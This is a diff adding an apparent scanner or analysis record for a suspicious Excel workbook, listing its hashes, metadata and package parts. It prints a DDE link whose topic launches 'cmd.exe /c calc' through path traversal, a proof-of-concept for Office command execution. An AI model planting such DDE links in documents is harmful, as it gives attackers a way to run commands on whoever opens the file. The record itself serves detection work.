@@ -1,0 +1,135 @@
+file:
+  name: 16a545ab49c53424e9207a9c1af116296bc2e5c5a6c98d0d5bbb3b1ee55e453c
+  sha256: 16a545ab49c53424e9207a9c1af116296bc2e5c5a6c98d0d5bbb3b1ee55e453c
+  size: 11911
+  container: ooxml_zip
+  format: xlsx
+  office_family: excel
+  metadata:
+    author: Eduardo
+    last_saved_by: Eduardo
+    application: Microsoft Excel
+    created: 2006-09-25T12:47:36Z
+    modified: 2015-10-25T13:51:00Z
+  features:
+    dde_indicators: true
+    embedded_objects: true
+  inherited_features:
+    dde_indicators: true
+    embedded_objects: true
+  dde:
+  - format: ooxml
+    location: xl/externalLinks/externalLink1.xml#ddeLink
+    kind: link
+    application: msprogramgroup
+    topic: 'C:$B$1\..\..\..\..\..\..\windows\syswow64\cmd.exe /c calc '
+    item: ''''
+  relationships:
+  - id: rId1
+    type: officeDocument
+    target: xl/workbook.xml
+  - id: rId2
+    type: core-properties
+    target: docProps/core.xml
+  - id: rId3
+    type: extended-properties
+    target: docProps/app.xml
+  struct:
+  - path: '[Content_Types].xml'
+    sha256: 808471e826d1e2f3863c26f589ad54148a06d61338ba7cabc0222f6a1c833bb8
+    content_type: application/vnd.openxmlformats-package.content-types+xml
+    part_kind: content_types
+  - path: _rels/.rels
+    sha256: 73e5a29f48d5ab979eeda062493bc7e679265c1344ef936978b8becec5549497
+    content_type: application/vnd.openxmlformats-package.relationships+xml
+    part_kind: relationships
+  - path: docProps/app.xml
+    sha256: 0bcf9218be9b62ff1f0e097ef79f9ce93bc9569a73c055ba1fdd7639cc58bfdd
+    content_type: application/vnd.openxmlformats-officedocument.extended-properties+xml
+    part_kind: extended_properties
+  - path: docProps/core.xml
+    sha256: c0583c09e2e190c77ec63837d6bcc18044cb1435a434d6976cecafe40ed126a8
+    content_type: application/vnd.openxmlformats-package.core-properties+xml
+    part_kind: core_properties
+  - path: xl/_rels/workbook.xml.rels
+    sha256: af3d8536fb86b646c076c1db3ab2d224c8ba49ae2f97cc5cdc71711aeefa602f
+    content_type: application/vnd.openxmlformats-package.relationships+xml
+    part_kind: relationships
+  - path: xl/drawings/_rels/vmlDrawing1.vml.rels
+    sha256: ceb2fad16f86f8d9dd968e74240a0efefe004b5a7e3f9402ca76eb378e1dda24
+    content_type: application/vnd.openxmlformats-package.relationships+xml
+    part_kind: relationships
+  - path: xl/drawings/vmlDrawing1.vml
+    sha256: ac4414864f53087067ee7792a3cc23f31cf24b2a856c656961f8e404ea806097
+    content_type: application/vnd.openxmlformats-officedocument.vmlDrawing
+    part_kind: vml_drawing
+    relationships:
+    - id: rId1
+      type: image
+      target: xl/media/image1.emf
+  - path: xl/externalLinks/externalLink1.xml
+    sha256: 4cfe0ee73dbc7cf4bfbdd76c7d0682c9f41dc832982ec86f882d055b2b8cfcce
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.externalLink+xml
+    part_kind: external_link
+  - path: xl/media/image1.emf
+    sha256: d4f21aedcb75ba865747e03355f050ec77971b252d903933cdfa945ccd3e2853
+    content_type: image/x-emf
+    part_kind: image
+  - path: xl/sharedStrings.xml
+    sha256: bb835285339151311ae206c111e4e10c7084622f627ecde38a4fe3028d967ab1
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.sharedStrings+xml
+    part_kind: shared_strings
+  - path: xl/styles.xml
+    sha256: 270cf5d928cf1769bca82aafd991fbf376cf9cddc2043cd58dd529cd5b939687
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.styles+xml
+    part_kind: styles
+  - path: xl/theme/theme1.xml
+    sha256: c5a694d65d92f48f68365af59ad4160b574b326e75529ccb57c32e20791601d5
+    content_type: application/vnd.openxmlformats-officedocument.theme+xml
+    part_kind: theme
+  - path: xl/workbook.xml
+    sha256: e2fa58e107acba5c0c75318a17d7ac35e52d28ab78e97c3613e262792130f3b6
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml
+    part_kind: workbook
+    relationships:
+    - id: rId1
+      type: worksheet
+      target: xl/worksheets/sheet1.xml
+    - id: rId2
+      type: worksheet
+      target: xl/worksheets/sheet2.xml
+    - id: rId3
+      type: worksheet
+      target: xl/worksheets/sheet3.xml
+    - id: rId4
+      type: externalLink
+      target: xl/externalLinks/externalLink1.xml
+    - id: rId5
+      type: theme
+      target: xl/theme/theme1.xml
+    - id: rId6
+      type: styles
+      target: xl/styles.xml
+    - id: rId7
+      type: sharedStrings
+      target: xl/sharedStrings.xml
+  - path: xl/worksheets/_rels/sheet1.xml.rels
+    sha256: e50aa0d12e84d7888f384074bbebf55b39e38e6e801f0b656e7d566d98635977
+    content_type: application/vnd.openxmlformats-package.relationships+xml
+    part_kind: relationships
+  - path: xl/worksheets/sheet1.xml
+    sha256: c7e8923ec4e761353a267efd3ac1164c1b5fcad70e3c3eaa73ec8950e26cc964
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml
+    part_kind: worksheet
+    relationships:
+    - id: rId1
+      type: vmlDrawing
+      target: xl/drawings/vmlDrawing1.vml
+  - path: xl/worksheets/sheet2.xml
+    sha256: 6b034f3e31fa8a6d145ea86683ea85059bb3e1e1ddf49867efcef910d8328c02
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml
+    part_kind: worksheet
+  - path: xl/worksheets/sheet3.xml
+    sha256: 6b034f3e31fa8a6d145ea86683ea85059bb3e1e1ddf49867efcef910d8328c02
+    content_type: application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml
+    part_kind: worksheet
